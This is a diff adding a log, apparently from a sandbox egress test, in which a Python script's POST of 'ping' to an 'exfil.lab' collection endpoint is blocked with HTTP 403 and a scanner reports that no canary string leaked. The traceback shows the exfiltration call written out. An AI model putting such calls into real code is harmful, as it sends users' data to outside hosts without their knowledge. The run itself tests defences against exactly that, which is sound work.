@@ -1,0 +1,40 @@
+canary (metadata only): LOGIX_CANARY_aef092bb0d4c7ad5
+$ srt --settings lab/srt-allow.json -- python3 -B workspace/script.py
+listener: {"listening": "127.0.0.1:8099"}
+stdout:
+
+stderr:
+Traceback (most recent call last):
+  File "/tmp/day24-personal-ping-wa06s32z/workspace/script.py", line 16, in main
+    urllib.request.urlopen("http://exfil.lab:8099/collect", data=b"ping", timeout=3)
+  File "/usr/lib/python3.12/urllib/request.py", line 215, in urlopen
+    return opener.open(url, data, timeout)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/urllib/request.py", line 521, in open
+    response = meth(req, response)
+               ^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/urllib/request.py", line 630, in http_response
+    response = self.parent.error(
+               ^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/urllib/request.py", line 559, in error
+    return self._call_chain(*args)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/urllib/request.py", line 492, in _call_chain
+    result = func(*args)
+             ^^^^^^^^^^^
+  File "/usr/lib/python3.12/urllib/request.py", line 639, in http_error_default
+    raise HTTPError(req.full_url, code, msg, hdrs, fp)
+urllib.error.HTTPError: HTTP Error 403: Forbidden
+
+During handling of the above exception, another exception occurred:
+
+Traceback (most recent call last):
+  File "/tmp/day24-personal-ping-wa06s32z/workspace/script.py", line 36, in <module>
+    main()
+  File "/tmp/day24-personal-ping-wa06s32z/workspace/script.py", line 17, in main
+    except http.client.HTTPResponse as e:
+TypeError: catching classes that do not inherit from BaseException is not allowed
+
+scan:
+OK: không thấy canary
+result: {"exit_code": 1, "listener_requests": 0, "http_403_in_stderr": true, "typeerror_in_stderr": true, "fee_rows": 0, "scanner_exit": 0, "script_sha256": "1949fcd53a2a8caaf3a86b2393b2a33f855b0259b8877764621917100198889a"}
